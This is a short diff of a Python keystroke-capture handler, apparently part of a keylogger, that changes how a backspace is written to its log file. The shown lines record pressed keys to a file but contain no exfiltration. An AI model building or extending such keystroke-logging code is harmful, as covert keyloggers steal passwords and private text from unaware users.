@@ -24,7 +24,7 @@ def on_press(key):
             elif key == keyboard.Key.tab:
                 f.write("\t")
             elif key == keyboard.Key.backspace:
-                f.write("[BACKSPACE]")
+                f.write(" ")
             elif key == keyboard.Key.esc:
                 f.write("[ESC]")
             elif key in IGNORAR:
